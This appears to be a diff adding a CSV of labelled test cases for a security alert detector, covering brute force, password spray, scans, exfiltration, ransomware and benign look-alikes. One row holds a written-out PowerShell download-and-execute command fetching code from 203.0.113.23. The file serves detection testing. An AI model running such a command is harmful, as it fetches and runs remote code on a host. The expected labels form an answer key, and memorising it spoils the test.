@@ -1,0 +1,45 @@
+case_id,description,expected_attack,expected_band,event_id,source,event_type,source_ip,destination_ip,username,hostname,severity,details
+attack-brute-force,Five failed logins from one source,true,medium,eval-bf-0,vpn,login_failure,198.51.100.11,,eval.user,,5,{}
+attack-brute-force,Five failed logins from one source,true,medium,eval-bf-1,vpn,login_failure,198.51.100.11,,eval.user,,5,{}
+attack-brute-force,Five failed logins from one source,true,medium,eval-bf-2,vpn,login_failure,198.51.100.11,,eval.user,,5,{}
+attack-brute-force,Five failed logins from one source,true,medium,eval-bf-3,vpn,login_failure,198.51.100.11,,eval.user,,5,{}
+attack-brute-force,Five failed logins from one source,true,medium,eval-bf-4,vpn,login_failure,198.51.100.11,,eval.user,,5,{}
+attack-account-compromise,Repeated failures followed by a successful login,true,high,eval-success-0,vpn,login_failure,198.51.100.12,,eval.admin,,5,{}
+attack-account-compromise,Repeated failures followed by a successful login,true,high,eval-success-1,vpn,login_failure,198.51.100.12,,eval.admin,,5,{}
+attack-account-compromise,Repeated failures followed by a successful login,true,high,eval-success-2,vpn,login_failure,198.51.100.12,,eval.admin,,5,{}
+attack-account-compromise,Repeated failures followed by a successful login,true,high,eval-success-3,vpn,login_failure,198.51.100.12,,eval.admin,,5,{}
+attack-account-compromise,Repeated failures followed by a successful login,true,high,eval-success-4,vpn,login_failure,198.51.100.12,,eval.admin,,5,{}
+attack-account-compromise,Repeated failures followed by a successful login,true,high,eval-success-final,vpn,login_success,198.51.100.12,,eval.admin,,9,{}
+attack-powershell,Encoded PowerShell command,true,high,eval-ps,edr,process_start,10.20.1.11,,eval.user,EVAL-PS-01,8,"{""command"":""powershell.exe -EncodedCommand SQBFAFgA""}"
+attack-malware,Malware alert that was not blocked,true,critical,eval-malware,edr,malware_detected,10.20.1.12,,eval.user,EVAL-MAL-01,9,"{""malware_name"":""Evaluation.Loader"",""action"":""not_blocked""}"
+attack-port-scan,Network service scan,true,medium,eval-scan,firewall,port_scan,198.51.100.13,10.20.0.0/24,,,6,"{""distinct_ports"":25}"
+attack-exfiltration,Outbound transfer greater than 50 MB,true,high,eval-exfil,proxy,data_transfer,10.20.1.14,203.0.113.14,eval.user,EVAL-EXF-01,8,"{""bytes_out"":80000000,""protocol"":""HTTPS""}"
+attack-ransomware,Mass file encryption,true,critical,eval-ransomware,edr,mass_file_encryption,10.20.1.15,,eval.user,EVAL-RAN-01,10,"{""files_modified"":1200,""extension"":"".locked""}"
+benign-single-login,One ordinary failed login,false,low,eval-benign-login,vpn,login_failure,10.20.2.11,,eval.user,,3,{}
+benign-powershell,Normal PowerShell command,false,low,eval-benign-ps,edr,process_start,10.20.2.12,,,EVAL-NORMAL-01,3,"{""process"":""powershell.exe"",""command"":""Get-Process""}"
+benign-small-transfer,Small routine data transfer,false,low,eval-benign-transfer,proxy,data_transfer,10.20.2.13,203.0.113.13,,,2,"{""bytes_out"":2000000,""protocol"":""HTTPS""}"
+benign-small-scan,Connection involving only a few ports,false,low,eval-benign-scan,firewall,network_connection,10.20.2.14,10.20.0.10,,,2,"{""distinct_ports"":3}"
+benign-dns,Routine DNS query,false,low,eval-benign-dns,dns,dns_query,10.20.2.15,,,,1,"{""query"":""updates.example.org"",""response_code"":""NOERROR""}"
+benign-approved-scan,Authorized vulnerability scanner,false,low,eval-approved-scan,firewall,port_scan,10.20.50.10,10.20.0.0/24,,,7,"{""distinct_ports"":80,""scanner_name"":""approved-scanner"",""change_ticket"":""CHG-1001""}"
+benign-approved-powershell,Approved administration script,false,low,eval-approved-ps,edr,process_start,10.20.50.11,,admin.user,EVAL-ADMIN-01,8,"{""command"":""powershell.exe -EncodedCommand approved-maintenance-script"",""change_ticket"":""CHG-1002""}"
+benign-backup-transfer,Legitimate scheduled backup,false,low,eval-backup-transfer,proxy,data_transfer,10.20.50.12,203.0.113.50,backup.service,BACKUP-01,8,"{""bytes_out"":150000000,""protocol"":""HTTPS"",""destination"":""approved-backup-provider"",""authorized"":true}"
+benign-admin-lockout,Expected administrator password reset,false,low,eval-admin-lockout-0,vpn,login_failure,10.20.50.13,,admin.user,,5,"{""change_ticket"":""CHG-1003""}"
+benign-admin-lockout,Expected administrator password reset,false,low,eval-admin-lockout-1,vpn,login_failure,10.20.50.13,,admin.user,,5,"{""change_ticket"":""CHG-1003""}"
+benign-admin-lockout,Expected administrator password reset,false,low,eval-admin-lockout-2,vpn,login_failure,10.20.50.13,,admin.user,,5,"{""change_ticket"":""CHG-1003""}"
+benign-admin-lockout,Expected administrator password reset,false,low,eval-admin-lockout-3,vpn,login_failure,10.20.50.13,,admin.user,,5,"{""change_ticket"":""CHG-1003""}"
+benign-admin-lockout,Expected administrator password reset,false,low,eval-admin-lockout-4,vpn,login_failure,10.20.50.13,,admin.user,,5,"{""change_ticket"":""CHG-1003""}"
+benign-lab-malware,Known lab test file detected,false,low,eval-lab-malware,edr,malware_detected,10.20.50.14,,lab.user,LAB-WS-01,9,"{""malware_name"":""EICAR-test-file"",""action"":""not_blocked"",""environment"":""isolated-lab"",""known_test"":true}"
+benign-backup-encryption,Authorized backup encryption job,false,low,eval-backup-encryption,edr,mass_file_encryption,10.20.50.15,,backup.service,BACKUP-02,10,"{""files_modified"":3000,""extension"":"".backup"",""approved_job"":true}"
+attack-slow-password-spray,Slow password spray with four attempts,true,medium,eval-slow-spray-0,vpn,login_failure,198.51.100.20,,target.user,,5,{}
+attack-slow-password-spray,Slow password spray with four attempts,true,medium,eval-slow-spray-1,vpn,login_failure,198.51.100.20,,target.user,,5,{}
+attack-slow-password-spray,Slow password spray with four attempts,true,medium,eval-slow-spray-2,vpn,login_failure,198.51.100.20,,target.user,,5,{}
+attack-slow-password-spray,Slow password spray with four attempts,true,medium,eval-slow-spray-3,vpn,login_failure,198.51.100.20,,target.user,,5,{}
+attack-slow-scan,Low-and-slow network discovery,true,medium,eval-slow-scan,firewall,network_connection,198.51.100.21,10.20.0.0/24,,,6,"{""distinct_ports"":19,""duration_minutes"":45}"
+attack-low-volume-exfiltration,Data theft below the static volume threshold,true,high,eval-low-exfil,proxy,data_transfer,10.20.50.22,203.0.113.22,compromised.user,EVAL-EXF-02,6,"{""bytes_out"":45000000,""destination"":""newly-registered-domain"",""sensitive_files"":18}"
+attack-unrecognized-obfuscation,Obfuscated PowerShell pattern not covered by current rule,true,high,eval-obfuscated-ps,edr,process_start,10.20.50.23,,attacker.user,EVAL-PS-02,8,"{""command"":""powershell.exe IEX(New-Object Net.WebClient).DownloadString('http://203.0.113.23/a')""}"
+benign-unlogged-admin-script,Legitimate emergency admin script without ticket,false,low,eval-unlogged-admin-ps,edr,process_start,10.20.60.11,,admin.user,EVAL-ADMIN-02,8,"{""command"":""powershell.exe -EncodedCommand emergency-maintenance""}"
+benign-unlogged-password-issue,User password issue without change-ticket context,false,low,eval-unlogged-login-0,vpn,login_failure,10.20.60.12,,ordinary.user,,5,{}
+benign-unlogged-password-issue,User password issue without change-ticket context,false,low,eval-unlogged-login-1,vpn,login_failure,10.20.60.12,,ordinary.user,,5,{}
+benign-unlogged-password-issue,User password issue without change-ticket context,false,low,eval-unlogged-login-2,vpn,login_failure,10.20.60.12,,ordinary.user,,5,{}
+benign-unlogged-password-issue,User password issue without change-ticket context,false,low,eval-unlogged-login-3,vpn,login_failure,10.20.60.12,,ordinary.user,,5,{}
+benign-unlogged-password-issue,User password issue without change-ticket context,false,low,eval-unlogged-login-4,vpn,login_failure,10.20.60.12,,ordinary.user,,5,{}
